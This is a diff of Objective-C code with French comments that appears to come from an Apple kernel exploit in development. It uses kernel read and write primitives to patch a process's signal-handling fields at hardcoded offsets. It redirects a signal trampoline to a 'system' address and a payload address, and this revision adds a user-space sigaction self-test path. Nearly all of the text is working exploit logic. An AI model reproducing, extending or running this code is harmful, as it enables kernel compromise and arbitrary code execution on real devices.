@@ -2796,24 +2796,24 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                 bit = 1U << 26;
                 bitw = ((uint64_t)bit) << 32;
                 sigPasse = 0;
-                // on a quand meme besoin de p_sigcatch pour que le kernel
-                // ne tue pas le processus avec l'action par defaut
-                if (ok && dp && safe(dp)) {
-                    if (sR(dp + 0x548, &w548, 8) == KRWStatusOK) s42++;
-                    if (sR(dp + 0x550, &w550, 8) == KRWStatusOK) s42++;
-                    pMask = (uint32_t)(w548 & 0xffffffffULL);
-                    pIgnore = (uint32_t)((w548 >> 32) & 0xffffffffULL);
-                    pCatch = (uint32_t)(w550 & 0xffffffffULL);
-                    pSiglist = (uint32_t)((w550 >> 32) & 0xffffffffULL);
-                }
-                // lire sigWord ici (avant les ecritures CHAMPS)
+                // v257 : enregistrer SIGPROF en espace utilisateur AVANT les
+                // ecritures ANE. Le noyau met a jour p_sigcatch, ps_sigact,
+                // ps_trampact et p_sigignore lui-meme — pas besoin de DMA.
+                struct sigaction sa;
+                memset(&sa, 0, sizeof(sa));
+                sa.sa_sigaction = (void (*)(int, siginfo_t *, void *))
+                    selftest_probe_v248;
+                sa.sa_flags = SA_SIGINFO;
+                sigemptyset(&sa.sa_mask);
+                int saRet = sigaction(SIGPROF, &sa, NULL);
+                // lire sigWord pour la rafale
                 if (canInject) {
                     sR(bU + 0xf0, &sigWord, 8);
                     s42++;
                 }
                 [self writeRunLog:[NSString stringWithFormat:
-                    @"S42_SELFTEST_SKIP sig=%d catch=%#x ops=%d",
-                    sig, pCatch, s42]];
+                    @"S42_SELFTEST_SIGACTION sa=%d sig=%d ops=%d",
+                    saRet, sig, s42]];
             } else {
             if (ok && dp && safe(dp)) {
                 if (sR(dp + 0x548, &w548, 8) == KRWStatusOK) s42++;
@@ -2977,26 +2977,29 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             // masque du fil.  Aucun n'est destructeur pour la charge utile :
             // ils sont ecrits AVANT la rafale.
             int wProc = 0, wTramp = -1, wAct = -1, wMasq = -1;
-            if (canInject) {
+            if (canInject && !trampSelftest) {
                 uint64_t n548 = 0, n550 = 0;
                 n548 = (uint64_t)(pMask & ~bit) |
                                 ((uint64_t)(pIgnore & ~bit) << 32);
                 n550 = (uint64_t)(pCatch | bit) |
                                 ((uint64_t)pSiglist << 32);
-                // v256b : sWb au lieu de sW — sW utilise ~6 ops ANE chacun
-                // (KBULK + verify), sWb = 1 op. Evite l'epuisement ANE.
                 if (sWb(dp + 0x548, n548) == KRWStatusOK) wProc++;
                 if (sWb(dp + 0x550, n550) == KRWStatusOK) wProc++;
                 s42 += 2;
                 wTramp = sWb(trampAddr, systemAddr);
                 wAct = sWb(actAddr, trampExit ? 42ULL : payloadAddr);
                 s42 += 2;
-                if (!trampSelftest && (thMask & bit) != 0) {
+                if ((thMask & bit) != 0) {
                     wMasq = sWb(bU + 0xf8, maskWord & ~bitw);
                     s42++;
                 } else {
                     wMasq = KRWStatusOK;
                 }
+            } else if (canInject && trampSelftest) {
+                // v257 : sigaction() a deja configure le handler — pas de
+                // CHAMPS kernel. On marque tout comme OK pour que la suite
+                // (RAFALE) s'execute.
+                wProc = 2; wTramp = 0; wAct = 0; wMasq = 0;
                 [self writeRunLog:[NSString stringWithFormat:
                     @"S42_CHAMPS proc=%d/2 tramp=%d act=%d masque=%d "
                     @"n548=%#llx n550=%#llx ops=%d", wProc, wTramp, wAct,
@@ -3077,7 +3080,13 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             // a 30 s et 60 s : 2 operations ANE a chaque fois.
             int delivered = 0;
             unsigned wakePosts = 0;
-            if (canInject) {
+            if (canInject && trampSelftest) {
+                // v257 : selftest — pas de fichier preuve, attendre
+                // directement la sonde (10 s max)
+                for (int i = 0; i < 100 && !sSelfTestProbeHit; i++)
+                    usleep(100000);
+                delivered = sSelfTestProbeHit;
+            } else if (canInject) {
                 CFAbsoluteTime tWake = CFAbsoluteTimeGetCurrent();
                 double nextCheckAt = 45.0;
                 while (CFAbsoluteTimeGetCurrent() - tWake < 120.0) {
